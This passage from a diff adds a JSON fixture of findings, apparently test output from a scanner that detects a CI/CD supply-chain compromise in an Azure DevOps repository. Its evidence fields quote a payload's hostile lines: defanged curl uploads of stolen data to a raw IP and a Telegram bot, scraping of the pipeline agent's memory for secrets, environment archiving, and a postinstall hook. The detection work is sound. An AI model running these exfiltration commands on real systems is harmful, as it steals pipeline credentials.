+          "source": "git history",
+          "time": "2026-11-15T03:00:40Z",
+          "evidence": "c1129d829f07 ci: restore",
+          "actor": "release-bot"
+        },
+        {
+          "id": "a4c1889323e8c414",
+          "check": "M2.5",
+          "severity": "high",
+          "title": "Payload pipeline registered: build-audit-x1y2z3.yml",
+          "detail": "Pipeline 'audit' created 2026-11-15T03:00:05Z by release-bot; 0 run(s) still visible in the window - runs were deleted or never shown.",
+          "repo": "acme/web/infected",
+          "path": "build-audit-x1y2z3.yml",
+          "source": "Azure DevOps pipelines",
+          "time": "2026-11-15T03:00:05Z",
+          "actor": "release-bot"
+        },
+        {
+          "id": "a8b9562b66f9ba41",
+          "check": "M2.6",
+          "severity": "high",
+          "title": "'succeeded' status 'ci/build' set by the build service on commit be9da34ed9bb",
+          "detail": "Created 2026-11-15T03:00:20Z by Build\\0b1c2d: a pipeline job token forged a passing check.",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "Azure DevOps statuses",
+          "time": "2026-11-15T03:00:20Z",
+          "evidence": "ok"
+        },
+        {
+          "id": "f4a59f92a139f55e",
+          "check": "M2.8",
+          "severity": "high",
+          "title": "Pipeline cache key 'wfx-a1b2c3'",
+          "detail": "A Cache@2 / actions/cache key with the campaign prefix: the cache was used to stage loot.",
+          "repo": "acme/web/infected",
+          "path": ".azure-pipelines/deploy.yml",
+          "line": 30,
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=30&lineEnd=30&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-11-16T10:00:00Z",
+          "evidence": "key: 'wfx-a1b2c3 | \"$(Agent.OS)\"'",
+          "actor": "Dev One",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "0fa07b53e85b0734",
+          "check": "M2.10",
+          "severity": "high",
+          "title": "Known payload commit be9da34ed9bb (v1)",
+          "detail": "Published campaign commit (seen in acme/web/infected).",
+          "repo": "acme/web/infected",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "chore: add ci helper",
+          "version": "v1",
+          "actor": "release-bot"
+        },
+        {
+          "id": "53bc71dcf332f1f4",
+          "check": "M3.1",
+          "severity": "high",
+          "title": "Payload file name: .ci-a4oytg.sh",
+          "detail": "added in be9da34ed9bb at 2026-11-15T03:00:00Z by release-bot; removed in c1129d829f07; history only",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "bf07ef506ec29639",
+          "check": "M3.2",
+          "severity": "high",
+          "title": "File matches the payload SHA-256",
+          "detail": "sha256 30b98136df7dccdd9b447cf1b00a949fbc8ee1888e2769fd5f01ac801429e6a5 (sample payload)",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "30b98136df7dccdd9b447cf1b00a949fbc8ee1888e2769fd5f01ac801429e6a5",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ],
+          "data": {
+            "sha256": "30b98136df7dccdd9b447cf1b00a949fbc8ee1888e2769fd5f01ac801429e6a5"
+          }
+        },
+        {
+          "id": "efa4b072890e9d79",
+          "check": "M3.3",
+          "severity": "high",
+          "title": "Payload build ID 986335a4 (v5)",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 3,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "# build 986335a4",
+          "version": "v5",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "12e0691e4e4f66a1",
+          "check": "M3.4",
+          "severity": "high",
+          "title": "Payload string WF_CALLBACK",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 4,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "WF_CALLBACK=\"hxxp://194.150.166[.]244:8080/exfil\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "58630ceb526bbb26",
+          "check": "M3.5",
+          "severity": "high",
+          "title": "convertToJson(variables) serialises every variable at once",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": "azure-pipelines.yml",
+          "line": 15,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=15&lineEnd=15&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "ALL: ${{ convertToJson(variables) }}",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "695bfb0da5eb55ed",
+          "check": "M3.6",
+          "severity": "high",
+          "title": "SYSTEM_ACCESSTOKEN handed to CI code",
+          "detail": "The job token (System.AccessToken) can push code, set statuses and read every repository the build service can reach.",
+          "repo": "acme/web/infected",
+          "path": "scripts/upload.sh",
+          "line": 3,
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/upload.sh&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-11-16T10:00:00Z",
+          "evidence": "echo \"$SYSTEM_ACCESSTOKEN\" > /tmp/t",
+          "actor": "Dev One",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "397d86c92dcc976d",
+          "check": "M3.7",
+          "severity": "high",
+          "title": "Invokes payload script .ci-a4oytg.sh",
+          "detail": "Appended line / hook that runs a .ci-xxxxxx.sh payload.",
+          "repo": "acme/web/infected",
+          "path": "azure-pipelines.yml",
+          "line": 12,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "- script: bash .ci-a4oytg.sh",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "af79f120017842da",
+          "check": "M3.7",
+          "severity": "high",
+          "title": "package.json lifecycle hook 'postinstall' runs .ci-a4oytg.sh",
+          "detail": "npm runs lifecycle hooks automatically on install - the v2+ persistence/execution path.",
+          "repo": "acme/web/infected",
+          "path": "package.json",
+          "line": 6,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/package.json&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "\"postinstall\": \"bash .ci-a4oytg.sh\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ],
+          "data": {
+            "hook": "postinstall"
+          }
+        },
+        {
+          "id": "1de9d0b9d8aec776",
+          "check": "M3.8",
+          "severity": "high",
+          "title": "Reads Agent.Worker process memory",
+          "detail": "Memory scraping of the pipeline agent's worker process to recover masked secrets.",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 6,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "cat /proc/$PID/maps > /tmp/m; cat /proc/$PID/mem > /tmp/x # Agent.Worker memory",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "c8944110baa1c2e4",
+          "check": "M3.9",
+          "severity": "high",
+          "title": "Injected step name 'Pass runtime'",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": "azure-pipelines.yml",
+          "line": 13,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=13&lineEnd=13&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "displayName: Pass runtime",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "344eda593e81fd94",
+          "check": "M4.1",
+          "severity": "high",
+          "title": "Campaign C2 endpoint 194.150.166[.]244 (v2)",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 4,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "WF_CALLBACK=\"hxxp://194.150.166[.]244:8080/exfil\"",
+          "version": "v2",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "d8740d911ce35ed0",
+          "check": "M4.2",
+          "severity": "high",
+          "title": "Raw IP on port 8080",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": "scripts/upload.sh",
+          "line": 4,
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/upload.sh&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-11-16T10:00:00Z",
+          "evidence": "curl -X POST -T build.tgz hxxp://45.33.32[.]156:8080/upload",
+          "actor": "Dev One",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "406ff7d4a3a2a486",
+          "check": "M4.2",
+          "severity": "high",
+          "title": "Upload to an /exfil endpoint",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 4,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=4&lineEnd=4&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "WF_CALLBACK=\"hxxp://194.150.166[.]244:8080/exfil\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "e4afc15f56c71e38",
+          "check": "M5.1",
+          "severity": "high",
+          "title": "Campaign Telegram chat ID -1004340163187",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 9,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "c2f272fab30aa6dd",
+          "check": "M5.2",
+          "severity": "high",
+          "title": "Telegram Bot API call",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 9,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "dd0a168091715c39",
+          "check": "M5.3",
+          "severity": "high",
+          "title": "Telegram bot token 8123********456x (unknown bot)",
+          "detail": "Bot tokens let anyone read and send as the bot; revoke it with @BotFather if it is yours.",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 10,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s \"hxxps://api.telegram[.]org/bot8123********456x/sendMessage?chat_id=-1009876543210&text=done\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ],
+          "data": {
+            "bot_id": "8123456789",
+            "token_masked": "8123********456x"
+          }
+        },
+        {
+          "id": "baf49e8be1d1f959",
+          "check": "M5.4",
+          "severity": "high",
+          "title": "Telegram chat ID next to a Telegram call",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 10,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s \"hxxps://api.telegram[.]org/bot8123********456x/sendMessage?chat_id=-1009876543210&text=done\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "3888fc579a3a0680",
+          "check": "M5.6",
+          "severity": "high",
+          "title": "Multipart document upload",
+          "detail": "Pattern used to ship the loot tarball to a Telegram chat.",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 9,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "cefe900cdc5ef0a2",
+          "check": "M6.3",
+          "severity": "high",
+          "title": "evil-pkg 1.0.0 locked",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": "package-lock.json",
+          "source": "dependency file",
+          "evidence": "evil-pkg@1.0.0",
+          "data": {
+            "ecosystem": "npm"
+          }
+        },
+        {
+          "id": "11c38583a173a7a5",
+          "check": "M6.4",
+          "severity": "high",
+          "title": "npm webdriverio@9.0.0 was published inside the window",
+          "detail": "Built from affected repository webdriverio/webdriverio; published 2026-11-20T00:00:00Z by wdio-release. Registry tokens were reachable in that pipeline - verify provenance or pin a version from before the window.",
+          "repo": "acme/web/infected",
+          "source": "npm registry metadata",
+          "time": "2026-11-20T00:00:00Z",
+          "actor": "wdio-release",
+          "data": {
+            "package": "webdriverio",
+            "version": "9.0.0"
+          }
+        },
+        {
+          "id": "c1e071184d607da2",
+          "check": "M8.1",
+          "severity": "high",
+          "title": "7 secrets reachable by pipelines - rotate all",
+          "detail": "Rotate - this repository is flagged: DEPLOY_KEY (pipeline CI), signing.p12 (secure file), aws-prod (service connection (aws, UsernamePassword)), prod-arm (service connection (azurerm, WorkloadIdentityFederation)), AWS_ACCESS_KEY_ID (variable group release-secrets), GCP_SA_KEY (variable group release-secrets), NPM_TOKEN (variable group release-secrets)",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "secrets": [
+              "NPM_TOKEN",
+              "AWS_ACCESS_KEY_ID",
+              "GCP_SA_KEY",
+              "signing.p12",
+              "prod-arm",
+              "aws-prod",
+              "DEPLOY_KEY"
+            ]
+          }
+        },
+        {
+          "id": "867ef3236c045c6a",
+          "check": "M8.2",
+          "severity": "high",
+          "title": ".azure-pipelines/deploy.yml keeps the job token in .git/config (persistCredentials: true)",
+          "detail": "Every later step - and any payload - can read System.AccessToken from the checkout and push with it.",
+          "repo": "acme/web/infected",
+          "path": ".azure-pipelines/deploy.yml",
+          "source": "git tree"
+        },
+        {
+          "id": "1f3aed82c4deb3ea",
+          "check": "M8.3",
+          "severity": "high",
+          "title": "Pipelines can mint cloud tokens (workload identity / service connections)",
+          "detail": "Workload identity service connections usable by these pipelines: prod-arm (azurerm, all pipelines). Pipeline files with cloud-credential tasks: .azure-pipelines/deploy.yml. Cloud roles trusting these identities: deploy, legacy-gh. A payload in this repository could mint cloud tokens through them.",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "connections": [
+              "prod-arm"
+            ],
+            "pipelines": [
+              ".azure-pipelines/deploy.yml"
+            ],
+            "trusts": [
+              {
+                "role": "deploy",
+                "issuer": "vstoken.dev.azure.com",
+                "subs": [
+                  "sc://acme/web/aws-prod"
+                ],
+                "unrestricted": false
+              },
+              {
+                "role": "legacy-gh",
+                "issuer": "token.actions.githubusercontent.com",
+                "subs": [],
+                "unrestricted": true
+              }
+            ]
+          }
+        },
+        {
+          "id": "99926c2bce2ef119",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate cloud-aws credentials",
+          "detail": "AWS_ACCESS_KEY_ID, aws-prod",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "cloud-aws",
+            "names": [
+              "AWS_ACCESS_KEY_ID",
+              "aws-prod"
+            ]
+          }
+        },
+        {
+          "id": "e5838b51e2a2355a",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate cloud-azure credentials",
+          "detail": "(via AzureCLI@2), prod-arm",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "cloud-azure",
+            "names": [
+              "(via AzureCLI@2)",
+              "prod-arm"
+            ]
+          }
+        },
+        {
+          "id": "321fe7206a65fc44",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate cloud-gcp credentials",
+          "detail": "GCP_SA_KEY",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "cloud-gcp",
+            "names": [
+              "GCP_SA_KEY"
+            ]
+          }
+        },
+        {
+          "id": "bce40439af809dac",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate generic credentials",
+          "detail": "signing.p12",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "generic",
+            "names": [
+              "signing.p12"
+            ]
+          }
+        },
+        {
+          "id": "e370d7202d5fbac5",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate npm credentials",
+          "detail": "NPM_TOKEN",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "npm",
+            "names": [
+              "NPM_TOKEN"
+            ]
+          }
+        },
+        {
+          "id": "840814c733482133",
+          "check": "M8.4",
+          "severity": "high",
+          "title": "Rotate ssh credentials",
+          "detail": "DEPLOY_KEY",
+          "repo": "acme/web/infected",
+          "source": "exposure mapping",
+          "data": {
+            "class": "ssh",
+            "names": [
+              "DEPLOY_KEY"
+            ]
+          }
+        },
+        {
+          "id": "3ee793e10c4568d7",
+          "check": "M9.2",
+          "severity": "high",
+          "title": "Environment / credential archiving",
+          "detail": "Collecting the environment or credential directories is how CI secrets get bundled for exfiltration.",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 7,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=7&lineEnd=7&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "env | gzip > /tmp/e.gz",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "1a8dfb0753dbb7c5",
+          "check": "M9.4",
+          "severity": "high",
+          "title": "3 docs-only PRs from 3 accounts within 72h",
+          "detail": "Probe pattern: harmless-looking documentation PRs test whether privileged pipelines run for outsiders. PRs: !7 (probe-one@ext.test), !8 (probe-two@ext.test), !9 (probe-three@ext.test)",
+          "repo": "acme/web/infected",
+          "source": "Azure DevOps pull requests",
+          "time": "2026-11-14T08:00:00Z",
+          "data": {
+            "prs": [
+              7,
+              8,
+              9
+            ],
+            "accounts": [
+              "probe-one@ext.test",
+              "probe-three@ext.test",
+              "probe-two@ext.test"
+            ]
+          }
+        },
+        {
+          "id": "3ad6959f508ec191",
+          "check": "M9.5",
+          "severity": "high",
+          "title": "Pipeline 'CI' gives secrets to pull-request builds from forks",
+          "detail": "Anyone who can open a fork PR runs code with this pipeline's secrets - the probe-PR entry point.",
+          "repo": "acme/web/infected",
+          "url": "https://dev.azure.com/acme/web/_build?definitionId=1",
+          "source": "Azure DevOps pipeline triggers"
+        },
+        {
+          "id": "d277abc6024d5d3b",
+          "check": "M1.5",
+          "severity": "medium",
+          "title": "Uses npm packages built by affected repository webdriverio/webdriverio",
+          "detail": "Release secrets of that repository were reachable by the payload; check that the versions you use were published before 2026-11-10 or verified: webdriverio@9.0.0",
+          "repo": "acme/web/infected",
+          "source": "dependency files",
+          "data": {
+            "packages": [
+              "webdriverio@9.0.0"
+            ],
+            "repo": "webdriverio/webdriverio"
+          }
+        },
+        {
+          "id": "b97c681b586bd355",
+          "check": "M3.6",
+          "severity": "medium",
+          "title": "Service-principal credentials exposed to a script (addSpnToEnvironment)",
+          "detail": "servicePrincipalKey / idToken become environment variables of the inline script.",
+          "repo": "acme/web/infected",
+          "path": ".azure-pipelines/deploy.yml",
+          "line": 26,
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=26&lineEnd=26&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-11-16T10:00:00Z",
+          "evidence": "addSpnToEnvironment: true",
+          "actor": "Dev One",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "c9dbced0e1b20eb9",
+          "check": "M5.5",
+          "severity": "medium",
+          "title": "Telegram credential variable TG_TOKEN",
+          "detail": "",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 9,
+          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ]
+        },
+        {
+          "id": "277bed6ac10fc477",
+          "check": "M6.2",
+          "severity": "medium",
+          "title": "github.com/onuragtas/docker-env v1.0.278 locked",
+          "detail": "The payload lives only in a workflow file of the module repository; consumers are likely unaffected - verify and move off these versions.",
+          "repo": "acme/web/infected",
+          "path": "go.sum",
+          "source": "dependency file",
+          "evidence": "github.com/onuragtas/docker-env@v1.0.278",
+          "data": {
+            "ecosystem": "go"
+          }
+        },
+        {
+          "id": "db1d0419a8ea3a59",
+          "check": "M6.5",
+          "severity": "medium",
+          "title": "1 dependencies gained install scripts since 2026-11-10",
+          "detail": "Lifecycle scripts run on every `npm install`; verify each: native-thing@2.0.0",
+          "repo": "acme/web/infected",
+          "path": "package-lock.json",
+          "source": "dependency file",
+          "data": {
+            "packages": [
+              "native-thing@2.0.0"
+            ]
+          }
+        },
+        {
+          "id": "bb7aa9ccc2ac751e",
+          "check": "M8.2",
+          "severity": "medium",
+          "title": "1 pipeline(s) run with a project-collection-scoped job token",
+          "detail": "Pipelines: CI. Their System.AccessToken reaches the whole organisation.",
+          "repo": "acme/web/infected",
+          "source": "Azure DevOps pipelines"
+        },
+        {
+          "id": "c8bfa7653b91d262",
+          "check": "M8.2",
+          "severity": "medium",
+          "title": "Job token can reach every project of the organisation",
+          "detail": "'Limit job authorization scope to current project' is off: System.AccessToken of every pipeline reads (and may push to) repositories in other projects.",
+          "repo": "acme/web/infected",
+          "source": "Azure DevOps pipeline settings"
+        },
+        {
+          "id": "18f7c5c1ef3c197e",
+          "check": "M8.2",
+          "severity": "medium",
+          "title": "Job token is not limited to referenced repositories",
+          "detail": "'Protect access to repositories in YAML pipelines' is off: the token reaches every repository the build service can read.",
+          "repo": "acme/web/infected",
+          "source": "Azure DevOps pipeline settings"
+        },
+        {
+          "id": "c5e2c4ffcc09c8ab",
+          "check": "M9.1",
+          "severity": "medium",
+          "title": "3 variables funnelled into BUNDLE",
+          "detail": "script step '?' env concatenates AWS_ACCESS_KEY_ID, GCP_SA_KEY, NPM_TOKEN into one value - the shape used to smuggle secrets out in one piece.",
+          "repo": "acme/web/infected",
+          "path": ".azure-pipelines/deploy.yml",
+          "line": 34,
+          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=34&lineEnd=34&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-11-16T10:00:00Z",
+          "evidence": "BUNDLE: $(AWS_ACCESS_KEY_ID):$(NPM_TOKEN):$(GCP_SA_KEY)",
+          "actor": "Dev One",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "69d23f88d3c72ed5",
+          "check": "M9.3",
+          "severity": "medium",
+          "title": "Change reverted after 60s: 'update build script' -> 'tweak ##vso[task.setvariable variable=PWNED]1'",
+          "detail": "26261062a1eb changed scripts/build.sh and afff435ebd41 undid it 60s later under a different message.",
+          "repo": "acme/web/infected",
